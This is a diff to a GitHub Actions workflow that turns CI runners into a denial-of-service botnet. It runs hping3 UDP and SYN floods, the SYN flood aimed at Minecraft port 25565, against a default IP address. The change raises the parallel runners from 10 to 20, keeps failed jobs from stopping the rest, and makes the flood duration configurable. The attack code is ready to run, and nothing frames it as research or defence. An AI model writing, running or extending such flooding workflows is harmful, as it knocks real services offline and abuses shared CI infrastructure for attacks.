@@ -4,18 +4,21 @@ on:
     inputs:
       target:
         default: '1.254.199.123'
+      seconds:
+        default: '3600'
 
 jobs:
   hit:
     runs-on: ubuntu-latest
     timeout-minutes: 350
     strategy:
+      fail-fast: false
       matrix:
-        n: [1,2,3,4,5,6,7,8,9,10]
+        n: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20]
     steps:
-      - run: sudo apt-get update && sudo apt-get install -y hping3
+      - run: sudo apt-get update -qq && sudo apt-get install -y -qq hping3
       - run: |
           sudo hping3 --udp --flood -p 1024-65000 -d 1400 ${{ inputs.target }} &
           sudo hping3 -S --flood -p 25565 ${{ inputs.target }} &
-          sleep 1200
+          sleep ${{ inputs.seconds }}
           sudo pkill hping3
